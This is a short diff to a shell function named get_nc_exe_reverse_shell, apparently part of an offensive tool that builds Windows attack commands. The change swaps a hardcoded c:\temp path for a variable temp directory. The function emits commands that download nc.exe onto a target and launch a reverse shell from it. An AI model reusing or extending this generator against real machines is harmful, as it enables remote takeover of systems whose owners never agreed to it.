@@ -73,9 +73,10 @@ get_nc_exe_reverse_shell() {
         return 0
     
     else 
-        echo "cd c:\\temp;"
-        generate_windows_download "nc.exe" "c:\\temp\\nc.exe"
-        echo "c:\\temp\\$reverse_shell"    
+        set_windows_temp_dir
+        echo "cd $temp_dir;"
+        generate_windows_download "nc.exe" "$temp_dir\\nc.exe"
+        echo "$temp_dir\\$reverse_shell"    
     fi
 }
 
